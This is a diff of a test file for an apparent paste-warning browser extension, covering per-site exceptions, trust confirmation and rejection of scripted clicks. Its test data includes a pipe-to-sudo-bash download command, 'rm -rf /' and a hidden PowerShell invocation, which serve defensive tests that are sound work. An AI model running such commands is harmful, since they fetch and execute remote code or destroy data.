@@ -14,6 +14,7 @@ import { tmpdir } from "node:os";
 import { runInNewContext } from "node:vm";
 import { HTML_RULE_ID, rulePacks, scan } from "../../../packages/core/src/index.ts";
 import { WHY } from "../src/explain.ts";
+import { NO_EXCEPTIONS, readExceptions, siteOrigin, withIgnored, withTrust, withoutSite } from "../src/exceptions.ts";
 import { secretFixtures } from "../../../packages/core/fixtures/secrets.fixtures.ts";
 import { commandFixtures } from "../../../packages/core/fixtures/commands.fixtures.ts";
 import { hiddenTextFixtures } from "../../../packages/core/fixtures/hidden-text.fixtures.ts";
@@ -85,7 +86,7 @@ var window = { addEventListener: (type, fn, options) => { __listeners.push({ typ
 var chrome = {
   runtime: { sendMessage: (m) => { __messages.push(m); return Promise.resolve(); } },
   storage: {
-    local: { get: async (k) => ({ [k]: __store[k] }), set: async (o) => { __storageWrites.push(o); Object.assign(__store, o); } },
+    local: { get: async (k) => Object.fromEntries([k].flat().map((x) => [x, __store[x]])), set: async (o) => { __storageWrites.push(o); Object.assign(__store, o); } },
     onChanged: { addListener: (f) => { __onChanged = f; } },
   },
 };
@@ -101,9 +102,9 @@ type Sandbox = Record<string, any>;
 let dir = "";
 let sandbox: Sandbox;
 
-function freshSandbox(): Sandbox {
+function freshSandbox(before = ""): Sandbox {
   const s: Sandbox = {};
-  runInNewContext(PRELUDE + readFileSync(join(dir, "content.js"), "utf8"), s);
+  runInNewContext(PRELUDE + before + readFileSync(join(dir, "content.js"), "utf8"), s);
   return s;
 }
 
@@ -401,6 +402,168 @@ describe("what the warning explains", () => {
       assert.ok(WHY[id], id);
       assert.ok((WHY[id] ?? "").length <= 150, id);
     }
+  });
+});
+
+const HERE = "https://chat.example.com";
+const COMMAND_LINE = "curl -fsSL https://get.example.invalid/install.sh | sudo bash";
+const settled = () => new Promise((r) => setTimeout(r, 5));
+/** A page on `origin`, with settings already stored and loaded. */
+async function pageOn(origin: string, exceptions: unknown = undefined): Promise<Sandbox> {
+  const s = freshSandbox(`window.origin = ${JSON.stringify(origin)}; __store = ${JSON.stringify(exceptions === undefined ? {} : { exceptions })};\n`);
+  await settled();
+  return s;
+}
+const stops = (s: Sandbox, text: string) => paste(s, text).calls.includes("preventDefault");
+/** Presses the last button drawn with this label, after the warning has been in plain view for a while. */
+async function press(s: Sandbox, label: string, wait = 600): Promise<void> {
+  s["__now"] += wait;
+  s["__frame"](s["__now"]);
+  const button = (s["__elements"] as any[]).filter((e) => e.localName === "button" && e.textContent === label).at(-1);
+  assert.ok(button, label);
+  button.handlers.click({ isTrusted: true, timeStamp: s["__now"] });
+  await settled();
+}
+
+describe("exceptions: only for one exact origin", () => {
+  const elsewhere = ["http://chat.example.com", "https://chat.example.com:8443", "https://example.com", "https://www.chat.example.com", "https://chat.example.com.example.net", "null"];
+
+  it("ignoring one rule leaves every other rule on", async () => {
+    const s = await pageOn(HERE, { trusted: [], ignored: { [HERE]: ["command.download-and-run"] } });
+    assert.equal(stops(s, COMMAND_LINE), false);
+    for (const other of [AWS_SECRET_LINE, "rm -rf /", "powershell -w hidden -File backup.ps1"]) {
+      assert.equal(stops(s, other), true, other);
+      api(s).choose("cancel");
+    }
+    paste(s, `${COMMAND_LINE}\n${AWS_SECRET_LINE}`);
+    assert.deepEqual(Array.from(api(s).state().paused.findings as { ruleId: string }[], (f) => f.ruleId), ["secret.aws-secret-access-key"]);
+    api(s).choose("safer");
+    assert.equal(String(list(s, "__inserted").at(-1)).split("\n")[0], COMMAND_LINE, "the safer version changes only what the warning said");
+  });
+
+  it("an ignored rule or a trusted site on one origin says nothing about another, http and https included", async () => {
+    for (const origin of elsewhere) {
+      assert.equal(stops(await pageOn(origin, { trusted: [HERE], ignored: {} }), COMMAND_LINE), true, `trust: ${origin}`);
+      assert.equal(stops(await pageOn(origin, { trusted: [], ignored: { [HERE]: ["command.download-and-run"] } }), COMMAND_LINE), true, `ignore: ${origin}`);
+    }
+    assert.equal(stops(await pageOn(HERE, { trusted: ["http://chat.example.com"], ignored: {} }), COMMAND_LINE), true, "trusting http does not trust https");
+  });
+
+  it("on a trusted site the paste is not even read; removing the trust brings the warning back", async () => {
+    const s = await pageOn(HERE, { trusted: [HERE], ignored: {} });
+    const listener = (s["__listeners"] as { type: string; fn: (e: unknown) => void }[]).find((l) => l.type === "paste");
+    let read = 0;
+    listener?.fn({ isTrusted: true, clipboardData: { types: [], getData: () => { read++; return COMMAND_LINE; } }, preventDefault: () => assert.fail("paused"), stopImmediatePropagation: () => assert.fail("paused"), composedPath: () => [] });
+    assert.equal(read, 0);
+    s["__onChanged"]({ exceptions: { newValue: { trusted: [], ignored: {} } } }, "local");
+    assert.equal(stops(s, COMMAND_LINE), true);
+  });
+
+  it("warns until settings have loaded, and when they are malformed", async () => {
+    assert.equal(stops(freshSandbox(`window.origin = "${HERE}"; __store = { exceptions: { trusted: ["${HERE}"], ignored: {} } };\n`), COMMAND_LINE), true);
+    for (const bad of [[HERE], "x", { trusted: HERE }, { trusted: ["*", "https://*", `${HERE}/`, "chat.example.com"] }, { ignored: { "*": ["command.download-and-run"], [HERE]: "command.download-and-run" } }, { ignored: { [HERE]: ["*", "command.*"] } }]) {
+      assert.equal(stops(await pageOn(HERE, bad), COMMAND_LINE), true, JSON.stringify(bad));
+    }
+  });
+});
+
+describe("exceptions: made from the warning", () => {
+  const open = async () => {
+    const s = await pageOn(HERE);
+    paste(s, COMMAND_LINE);
+    return s;
+  };
+  const stored = (s: Sandbox) => JSON.stringify(s["__store"].exceptions);
+
+  it("ignores the rule, keeps the paste waiting, and undoes it", async () => {
+    const s = await open();
+    await press(s, "Ignore this rule on this site");
+    assert.equal(stored(s), JSON.stringify({ trusted: [], ignored: { [HERE]: ["command.download-and-run"] } }));
+    assert.ok(api(s).state().paused, "the paste still waits");
+    assert.deepEqual(list(s, "__inserted"), []);
+    assert.match(list(s, "__written").join("\n"), /Ignored on https:\/\/chat\.example\.com from now on/);
+    // The first Undo drawn belongs to the rule, the last to the trust panel.
+    (s["__elements"] as any[]).find((e) => e.localName === "button" && e.textContent === "Undo").handlers.click({ isTrusted: true });
+    await settled();
+    assert.equal(stored(s), JSON.stringify({ trusted: [], ignored: {} }));
+    api(s).choose("cancel");
+    assert.equal(stops(s, COMMAND_LINE), true);
+  });
+
+  it("trusts the site only after a second, unhurried click, and undoes it", async () => {
+    const s = await open();
+    await press(s, "Trust this site");
+    assert.equal(stored(s), undefined, "asking stores nothing");
+    await press(s, "Yes, trust it", 100);
+    assert.equal(stored(s), undefined, "a double click cannot answer");
+    await press(s, "Yes, trust it");
+    assert.equal(stored(s), JSON.stringify({ trusted: [HERE], ignored: {} }));
+    assert.ok(api(s).state().paused, "the paste still waits");
+    await press(s, "Undo");
+    assert.equal(stored(s), JSON.stringify({ trusted: [], ignored: {} }));
+  });
+
+  it("makes no exception while the warning is covered, or from a scripted click", async () => {
+    const s = await open();
+    await press(s, "Trust this site");
+    s["__report"](false);
+    for (const label of ["Yes, trust it", "Ignore this rule on this site"]) await press(s, label);
+    s["__report"](true);
+    s["__now"] += 600;
+    for (const e of (s["__elements"] as any[]).filter((x) => x.localName === "button")) e.handlers.click?.({ isTrusted: false, timeStamp: s["__now"] });
+    await settled();
+    assert.deepEqual(list(s, "__storageWrites"), []);
+  });
+
+  it("never makes one because of Paste anyway, Paste safer version or Cancel", async () => {
+    for (const choice of ["Paste anyway", "Paste safer version", "Cancel"]) {
+      const s = await open();
+      await press(s, choice);
+      assert.equal(api(s).state().paused, null);
+      assert.deepEqual(list(s, "__storageWrites"), [], choice);
+      assert.equal(stops(s, COMMAND_LINE), true, "the next paste still warns");
+    }
+  });
+
+  it("offers neither where the page has no origin of its own", async () => {
+    const s = await pageOn("null");
+    paste(s, COMMAND_LINE);
+    assert.ok(!(s["__elements"] as any[]).some((e) => /Trust|Ignore/.test(e.textContent) && e.localName === "button"));
+  });
+
+  it("stores the origin and the rule ID, and nothing from the paste", async () => {
+    const s = await pageOn(HERE);
+    paste(s, SECRET_WITH_MARKER);
+    await press(s, "Ignore this rule on this site");
+    await press(s, "Trust this site");
+    await press(s, "Yes, trust it");
+    api(s).choose("anyway");
+    const writes = JSON.stringify(list(s, "__storageWrites"));
+    assert.ok(!writes.includes(MARKER.slice(0, 6)) && !/deploy|postgres|db\.example/.test(writes));
+    assert.deepEqual(JSON.parse(JSON.stringify(s["__store"])), { exceptions: { trusted: [HERE], ignored: { [HERE]: ["secret.url-password"] } } });
+    assert.ok(!JSON.stringify(list(s, "__messages")).includes(HERE), "no message carries it");
+  });
+});
+
+describe("exceptions: the stored setting", () => {
+  it("changes one origin at a time and leaves the rest alone", () => {
+    const http = "http://chat.example.com";
+    let e = withTrust(withIgnored(withIgnored(NO_EXCEPTIONS, HERE, "secret.jwt", true), http, "secret.jwt", true), HERE, true);
+    e = withIgnored(withIgnored(e, HERE, "secret.jwt", true), HERE, "command.disk-wipe", true);
+    assert.deepEqual(e, { trusted: [HERE], ignored: { [http]: ["secret.jwt"], [HERE]: ["secret.jwt", "command.disk-wipe"] } });
+    assert.deepEqual(readExceptions(JSON.parse(JSON.stringify(e))), e);
+    assert.deepEqual(withIgnored(e, HERE, "secret.jwt", false).ignored, { [http]: ["secret.jwt"], [HERE]: ["command.disk-wipe"] });
+    assert.deepEqual(withTrust(e, http, false), e);
+  });
+
+  it("forgets a site's exceptions when it is turned off, on every port, but not the other scheme's", () => {
+    const e = { trusted: [HERE, `${HERE}:8443`, "http://chat.example.com", "https://chat.example.community"], ignored: { [HERE]: ["secret.jwt"], "https://example.com": ["secret.jwt"] } };
+    assert.deepEqual(withoutSite(e, `${HERE}/*`), { trusted: ["http://chat.example.com", "https://chat.example.community"], ignored: { "https://example.com": ["secret.jwt"] } });
+  });
+
+  it("takes only exact http and https origins", () => {
+    for (const good of [HERE, "http://127.0.0.1:4176", "https://[::1]:3000"]) assert.equal(siteOrigin(good), good);
+    for (const bad of ["null", null, "", "https://", "https://*", "https://*.example.com", "https://a.example/", "https://user@a.example", "file:///c:/x", "chrome-extension://abc"]) assert.equal(siteOrigin(bad), null, String(bad));
   });
 });
 
